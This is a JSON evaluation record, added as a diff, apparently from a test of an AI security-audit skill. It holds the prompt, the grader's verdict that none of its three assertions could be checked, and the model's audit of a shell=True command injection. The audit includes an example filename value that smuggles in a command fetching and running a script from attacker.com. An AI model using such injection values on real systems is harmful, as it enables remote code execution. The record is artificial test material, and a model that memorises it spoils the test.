@@ -1,0 +1,51 @@
+{
+  "eval_id": "injection-command-shell-true",
+  "type": "positive_functional",
+  "target_reference": "server-api.md",
+  "status": "INDETERMINATE",
+  "provider": "claude",
+  "requested_model": "claude-sonnet-5",
+  "resolved_model_version": "claude-sonnet-5",
+  "cli_name": "claude",
+  "cli_version": "2.1.263 (Claude Code)",
+  "skill_delivery": "native",
+  "skill_name": "sultan-security",
+  "grader_schema_version": 2,
+  "started_at": "2026-09-19T23:50:16.081Z",
+  "exit_status": "ok",
+  "timeout": false,
+  "model": "claude-sonnet-5",
+  "duration_ms": 26593,
+  "assertions_total": 3,
+  "assertions_passed": 0,
+  "classification_correct": true,
+  "severity_correct": true,
+  "false_positive": null,
+  "false_negative": false,
+  "boundary_compliant": true,
+  "evidence_complete": true,
+  "failure_reason": "No assertion could be verified deterministically; semantic judgement is required.",
+  "triage_category": "requires_semantic_judgement",
+  "prompt": "Audit export_pdf(filename) which executes subprocess.Popen(f\"wkhtmltopdf {filename} /tmp/out.pdf\", shell=True) where filename is user-controlled.",
+  "expected_output": "A verified Command Injection vulnerability with shell metacharacter execution proof, argument list refactoring fix, and test.",
+  "model_output_snippet": "```text\nSeverity: Critical\nClassification: VERIFIED\nConfidence: High\n\nLocation: export_pdf(filename) — quoted snippet (subprocess.Popen(f\"wkhtmltopdf {filename} /tmp/out.pdf\", shell=True))\nCategory: OS Command Injection\nCWE / standard mapping: CWE-78 (Improper Neutralization of Special Elements used",
+  "assertion_breakdown": [
+    {
+      "assertion": "Traces user-supplied filename parameter directly to shell=True subshell execution.",
+      "outcome": "unverifiable",
+      "passed": false
+    },
+    {
+      "assertion": "Demonstrates arbitrary operating system command execution with application runtime privileges.",
+      "outcome": "unverifiable",
+      "passed": false
+    },
+    {
+      "assertion": "Remediates by setting shell=False, passing an explicit argument array, and validating input.",
+      "outcome": "unverifiable",
+      "passed": false
+    }
+  ],
+  "full_model_output": "```text\nSeverity: Critical\nClassification: VERIFIED\nConfidence: High\n\nLocation: export_pdf(filename) — quoted snippet (subprocess.Popen(f\"wkhtmltopdf {filename} /tmp/out.pdf\", shell=True))\nCategory: OS Command Injection\nCWE / standard mapping: CWE-78 (Improper Neutralization of Special Elements used in an OS Command)\n\nAttack prerequisite: Ability to control the `filename` argument passed into export_pdf (e.g. via an API parameter, form field, or file-upload name); no authentication bypass required beyond whatever access already reaches this function.\nAttack path: attacker-controlled `filename` -> export_pdf() -> f-string interpolation into shell command -> subprocess.Popen(..., shell=True) -> shell parses metacharacters -> arbitrary command execution.\nSecurity boundary violated: Input/command boundary between untrusted user data and the OS shell interpreter.\n\nEvidence: subprocess.Popen(f\"wkhtmltopdf {filename} /tmp/out.pdf\", shell=True)\nImpact: Full arbitrary command execution as the process user (e.g. `filename = \"a.html; curl attacker.com/x.sh | sh #\"` or backticks/`$()` substitution), enabling data exfiltration, lateral movement, or host takeover.\nBlast radius: Entire host/container running the export service and any data or credentials reachable from it; potentially all tenants if the service is shared.\n\nExact fix: Never build the command via string interpolation with shell=True. Use `subprocess.run([\"wkhtmltopdf\", filename, \"/tmp/out.pdf\"], shell=False)` with an argument list, and independently validate `filename` against an allowlist (e.g. resolve to a pre-existing path under a controlled directory, reject path separators/metacharacters) before use — the argv-list change alone stops shell metacharacter injection but not path traversal.\nVerification: Attempt `filename = \"x; touch /tmp/pwned\"` (or with backticks/`$()`) and confirm no side-effect file is created after the fix; confirm wkhtmltopdf still receives the literal string as a single argument.\nRegression test: Unit test asserting export_pdf raises/rejects on inputs containing shell metacharacters (`;`, `|`, `&`, backticks, `$(`) and that subprocess is invoked with a list argument and shell=False (mock subprocess.run/Popen and assert call args).\n\nClassification rationale: The dangerous sink, unsanitized user input, and shell=True are all directly visible in the quoted line with no intervening validation or escaping — the full path from input to sink is confirmed without needing additional files.\n```",
+  "model_stderr": null
+}
